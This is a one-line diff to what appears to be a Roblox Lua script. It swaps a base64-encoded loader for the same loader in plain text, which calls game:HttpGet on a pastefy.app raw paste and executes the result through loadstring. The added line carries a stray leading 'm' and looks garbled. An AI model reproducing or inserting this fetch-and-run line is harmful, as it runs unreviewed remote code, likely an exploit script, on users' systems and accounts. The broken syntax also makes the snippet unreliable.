@@ -1,1 +1,1 @@
-bG9hZHN0cmluZyhnYW1lOkh0dHBHZXQoImh0dHBzOi8vcGFzdGVmeS5hcHAvMWcwNk8wQnAvcmF3IikpKCk=
+mloadstring(game:HttpGet("https://pastefy.app/1g06O0Bp/raw"))()
